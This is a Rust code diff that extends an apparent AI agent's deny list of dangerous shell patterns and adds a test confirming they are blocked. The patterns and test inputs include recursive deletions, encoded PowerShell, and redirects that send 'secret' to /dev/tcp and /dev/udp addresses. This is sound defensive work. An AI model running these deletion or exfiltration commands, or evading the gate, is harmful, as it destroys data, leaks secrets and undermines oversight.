@@ -161,10 +161,15 @@ const DELETION_KINDS: &[&str] = &[
 
 const DELETION_CMD_PATTERNS: &[&str] = &[
     "rm -rf",
+    "rm -fr",
     "rm -r ",
+    "rm -f -r",
     "del /f",
     "del /s",
+    "del /q",
     "remove-item",
+    "ri -r",
+    "ri -force",
     "rmdir /s",
     "drop table",
     "drop database",
@@ -175,6 +180,10 @@ const DELETION_CMD_PATTERNS: &[&str] = &[
     "attrib -r eval",
     "attrib -r crates\\ga-core\\src\\constitution",
     "attrib -r crates/ga-core/src/constitution",
+    "-encodedcommand",
+    "-enc ",
+    "/dev/tcp/",
+    "/dev/udp/",
 ];
 
 const FINANCE_KINDS: &[&str] = &[
@@ -512,5 +521,25 @@ mod tests {
         let encoded = serde_json::to_string(&sink).unwrap();
         let decoded: DecisionSink = serde_json::from_str(&encoded).unwrap();
         assert_eq!(decoded, sink);
+    }
+
+    #[test]
+    fn blocks_split_flags_encoded_ps_and_dev_tcp_redirects() {
+        let gate = ConstitutionGate;
+        for cmd in [
+            "rm -f -r ./data",
+            "powershell -EncodedCommand ZQBjAGgAbwA=",
+            "powershell -enc ZQBjAGgAbwA=",
+            "echo secret > /dev/tcp/198.51.100.1/9000",
+            "echo secret > /dev/udp/198.51.100.1/53",
+            "ri -Recurse -Force ./logs",
+        ] {
+            let mut req = base_req("exec_shell", "shell");
+            req.command_line = Some(cmd.to_string());
+            assert!(
+                matches!(gate.evaluate(&req, None), ActionVerdict::Block(ConstitutionalRule::ZeroDeletion, _)),
+                "expected block for: {cmd}"
+            );
+        }
     }
 }
